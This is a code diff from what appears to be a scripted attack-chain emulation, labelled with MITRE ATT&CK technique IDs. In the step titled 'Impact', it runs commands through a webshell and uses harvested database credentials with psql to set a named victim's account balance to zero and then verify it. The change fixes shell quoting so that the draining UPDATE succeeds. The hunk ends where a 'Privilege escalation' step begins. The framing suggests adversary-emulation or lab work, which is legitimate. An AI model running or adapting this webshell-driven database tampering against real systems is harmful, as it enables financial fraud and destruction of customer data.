@@ -42,14 +42,18 @@ export async function runScripted() {
   console.log("  ", (await runWebshell(`cat ${APP_PROPS}`)).output.replace(/\n/g, "\n   "));
 
   // 5. Impact — drain the victim
+  // NOTE: the webshell runs each command through `/bin/sh -c`, which expands `$$`
+  // to the shell PID — so Postgres dollar-quoting ($$victim$$) becomes
+  // "<pid>victim<pid>" and the UPDATE matches nothing. Single-quote the value
+  // instead; single quotes are literal inside the double-quoted `-c "..."` arg.
   report("Impact (T1565.001)", `Draining ${VICTIM}'s balance to $0 via a DB write from the web tier`);
   const drain =
     `PGPASSWORD=${DB.password} psql -h ${DB.host} -U ${DB.user} -d ${DB.name} ` +
-    `-c "UPDATE customers SET balance=0 WHERE username=$$${VICTIM}$$"`;
+    `-c "UPDATE customers SET balance=0 WHERE username='${VICTIM}'"`;
   console.log("   psql:", (await runWebshell(drain)).output);
   const bal =
     `PGPASSWORD=${DB.password} psql -h ${DB.host} -U ${DB.user} -d ${DB.name} ` +
-    `-t -A -c "SELECT username||' balance='||balance FROM customers WHERE username=$$${VICTIM}$$"`;
+    `-t -A -c "SELECT username||' balance='||balance FROM customers WHERE username='${VICTIM}'"`;
   console.log("   verify:", (await runWebshell(bal)).output);
 
   // 6. Privilege escalation
